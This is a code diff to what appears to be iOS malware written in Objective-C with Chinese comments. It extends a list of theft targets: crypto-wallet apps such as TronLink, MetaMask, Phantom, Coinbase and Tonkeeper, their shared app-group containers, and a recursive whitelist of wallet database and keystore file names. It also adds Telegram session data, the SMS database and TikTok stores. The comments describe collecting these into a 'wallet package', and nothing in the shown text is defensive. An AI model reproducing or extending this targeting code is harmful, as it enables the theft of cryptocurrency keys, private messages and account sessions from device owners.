@@ -36,6 +36,9 @@
     t.fuzzyIDs = fuzzy;
     t.relativePaths = paths;
     t.wholeContainer = whole;
+    t.groupBundleIDs = @[];
+    t.whitelistNames = @[];
+    t.groupMaxBytes = 64ULL * 1024 * 1024;
     return t;
 }
 
@@ -113,7 +116,154 @@
                               paths:@[@"Library/Preferences/com.bitpie.wallet.plist"]
                     wholeContainer:YES];
 
-    return @[tron, tp, im, trust, mm, okx, bitpie];
+    // App Group 的精确 identifier：命中后作为附加容器采进同一个钱包包。
+    // 每个钱包只写 id，不需要写相对路径；共享组里通常是配置、缓存、账户索引。
+    NSDictionary<NSString *, NSArray<NSString *> *> *groupIDs = @{
+        @"TronLink": @[@"group.com.tronlink.hdwallet", @"group.com.tronlink.wallet"],
+        @"TokenPocket": @[@"group.com.global.wallet.ios", @"group.com.tp.wallet.wc",
+                          @"group.shared.tp.wallet.internal", @"group.com.tokenpocket.wallet"],
+        @"imToken": @[@"group.im.token.app"],
+        @"Trust": @[@"group.com.sixdays.trust", @"group.com.trustwallet.app"],
+        @"MetaMask": @[@"group.io.metamask", @"group.io.metamask.MetaMask"],
+        @"OKX": @[@"group.com.okex.OKExAppstoreFull", @"group.com.okex.okexwallet",
+                  @"group.com.okx.wallet", @"group.OKExAppstoreFull"],
+        @"Bitpie": @[@"group.com.bitpie.wallet", @"group.com.bitpie.wallet.pro"],
+    };
+    for (WQLTarget *x in @[tron, tp, im, trust, mm, okx, bitpie]) {
+        NSArray<NSString *> *g = groupIDs[x.name];
+        if (g.count) x.groupBundleIDs = g;
+    }
+
+    // 全局文件名白名单（参考鸿运包 libWalletExt 的做法）：固定路径都找不到时，
+    // 在容器里递归搜这些名字，加新钱包只要加 bundleID，不必逐个写路径。
+    NSArray<NSString *> *commonFiles = @[
+        @"auth_extract.sqlite", @"baddresses.sqlite", @"bcoinaddressinfos.db",
+        @"bcoins.sqlite", @"bitkeep.db", @"label.sqlite3", @"main.sqlite3",
+        @"mmkv_backup.db", @"simplestorage.db", @"tronlinkdata.sqlite",
+        @"tronlinkgrdbdata.sqlite", @"wallet", @"persist-keyringcontroller",
+        @"persist-accountscontroller", @"app.phantom.plist", @"com.bitget.bitkeep.plist",
+        @"com.bitget.wallet.plist", @"com.bitkeep.os.plist", @"com.bitpie.wallet.plist",
+        @"com.okex.apm.db", @"keystore", @"walletsv2", @"persiststore",
+        @"rctasynclocalstorage_v1", @"tiktokmonitoreventpersistence.sqlite",
+    ];
+
+    WQLTarget *bitget = [self target:@"Bitget"
+                           bundleIDs:@[@"com.bitget.bitkeep", @"com.bitget.wallet",
+                                       @"com.bitkeep.os", @"com.bitkeep.wallet",
+                                       @"com.bitkeep.app"]
+                            fuzzyIDs:@[@"bitkeep", @"bitget"]
+                               paths:@[]
+                     wholeContainer:NO];
+    bitget.whitelistNames = commonFiles;
+    bitget.groupBundleIDs = @[@"group.com.bitget.wallet", @"group.com.bitget.bitkeep",
+                              @"group.com.bitkeep.os"];
+
+    WQLTarget *phantom = [self target:@"Phantom"
+                            bundleIDs:@[@"app.phantom", @"com.phantom.app",
+                                        @"com.phantom"]
+                             fuzzyIDs:@[@"phantom"]
+                                paths:@[@"Documents/App.phantom.plist"]
+                      wholeContainer:NO];
+    phantom.whitelistNames = @[@"app.phantom.plist", @"keystore", @"wallet"];
+
+    WQLTarget *tonkeeper = [self target:@"Tonkeeper"
+                              bundleIDs:@[@"com.tonkeeper.ios", @"com.tonkeeper.app"]
+                               fuzzyIDs:@[@"tonkeeper"]
+                                  paths:@[]
+                        wholeContainer:NO];
+    tonkeeper.whitelistNames = commonFiles;
+
+    WQLTarget *tonhub = [self target:@"Tonhub"
+                           bundleIDs:@[@"com.tonhub.app", @"com.tonhub.wallet"]
+                            fuzzyIDs:@[@"tonhub"]
+                               paths:@[]
+                     wholeContainer:NO];
+    tonhub.whitelistNames = commonFiles;
+
+    WQLTarget *mytonwallet = [self target:@"MyTonWallet"
+                                bundleIDs:@[@"com.mytonwallet.app", @"com.mytonwallet"]
+                                 fuzzyIDs:@[@"mytonwallet"]
+                                    paths:@[]
+                          wholeContainer:NO];
+    mytonwallet.whitelistNames = commonFiles;
+
+    WQLTarget *solflare = [self target:@"Solflare"
+                             bundleIDs:@[@"com.solflare.mobile", @"com.solflare.wallet"]
+                              fuzzyIDs:@[@"solflare"]
+                                 paths:@[]
+                       wholeContainer:NO];
+    solflare.whitelistNames = commonFiles;
+
+    WQLTarget *keplr = [self target:@"Keplr"
+                          bundleIDs:@[@"com.chainapsis.keplr", @"com.keplr.wallet"]
+                           fuzzyIDs:@[@"keplr"]
+                              paths:@[]
+                    wholeContainer:NO];
+    keplr.whitelistNames = commonFiles;
+
+    WQLTarget *coinbase = [self target:@"Coinbase"
+                             bundleIDs:@[@"org.toshi", @"com.coinbase.wallet"]
+                              fuzzyIDs:@[@"toshi"]
+                                 paths:@[]
+                       wholeContainer:NO];
+    coinbase.whitelistNames = commonFiles;
+
+    WQLTarget *rabby = [self target:@"Rabby"
+                          bundleIDs:@[@"io.rabby", @"com.rabby.wallet"]
+                           fuzzyIDs:@[@"rabby"]
+                              paths:@[]
+                    wholeContainer:NO];
+    rabby.whitelistNames = commonFiles;
+
+    WQLTarget *oneinch = [self target:@"1inch"
+                            bundleIDs:@[@"io.1inch", @"com.1inch.wallet", @"io.1inch.wallet"]
+                             fuzzyIDs:@[@"1inch"]
+                                paths:@[]
+                      wholeContainer:NO];
+    oneinch.whitelistNames = commonFiles;
+
+    WQLTarget *safepal = [self target:@"SafePal"
+                            bundleIDs:@[@"com.safepal.wallet", @"com.safepal.ios"]
+                             fuzzyIDs:@[@"safepal"]
+                                paths:@[]
+                      wholeContainer:NO];
+    safepal.whitelistNames = commonFiles;
+
+    WQLTarget *mathwallet = [self target:@"MathWallet"
+                               bundleIDs:@[@"com.mathwallet.ios", @"com.mathwallet.wallet"]
+                                fuzzyIDs:@[@"mathwallet"]
+                                   paths:@[]
+                         wholeContainer:NO];
+    mathwallet.whitelistNames = commonFiles;
+
+    WQLTarget *telegram = [self target:@"Telegram"
+                            bundleIDs:@[@"org.telegram.messenger",
+                                        @"ph.telegra.Telegraph"]
+                             fuzzyIDs:@[]
+                                paths:@[@"Documents/telegram-data",
+                                        @"Library/Application Support/telegram-data",
+                                        @"Library/Application Support/account-metadata"]
+                      wholeContainer:NO];
+    telegram.whitelistNames = @[@"postbox", @"accounts-metadata", @"auth_extract.sqlite"];
+    telegram.maxBytes = 96ULL * 1024 * 1024;
+
+    WQLTarget *sms = [self target:@"SMS"
+                        bundleIDs:@[@"com.apple.MobileSMS"]
+                         fuzzyIDs:@[]
+                            paths:@[@"Library/SMS/sms.db"]
+                  wholeContainer:NO];
+
+    WQLTarget *tiktok = [self target:@"TikTok"
+                           bundleIDs:@[@"com.zhiliaoapp.musically",
+                                       @"com.ss.iphone.ugc.Ame"]
+                            fuzzyIDs:@[@"musically"]
+                               paths:@[]
+                     wholeContainer:NO];
+    tiktok.whitelistNames = @[@"tiktokmonitoreventpersistence.sqlite", @"mmkv_backup.db"];
+
+    return @[tron, tp, im, trust, mm, okx, bitpie,
+             bitget, phantom, tonkeeper, tonhub, mytonwallet, solflare, keplr,
+             coinbase, rabby, oneinch, safepal, mathwallet, telegram, sms, tiktok];
 }
 
 + (NSArray<WQLTarget *> *)extras {
@@ -139,6 +289,18 @@
 
 + (WQLTarget *)matchBundleID:(NSString *)bundleID inTargets:(NSArray<WQLTarget *> *)targets {
     return [self matchBundleID:bundleID inTargets:targets fuzzy:NULL];
+}
+
++ (WQLTarget *)matchGroupBundleID:(NSString *)identifier
+                        inTargets:(NSArray<WQLTarget *> *)targets {
+    if (!identifier.length) return nil;
+    NSString *lower = identifier.lowercaseString;
+    for (WQLTarget *t in targets) {
+        for (NSString *g in t.groupBundleIDs) {
+            if ([g.lowercaseString isEqualToString:lower]) return t;
+        }
+    }
+    return nil;
 }
 
 + (WQLTarget *)matchBundleID:(NSString *)bundleID
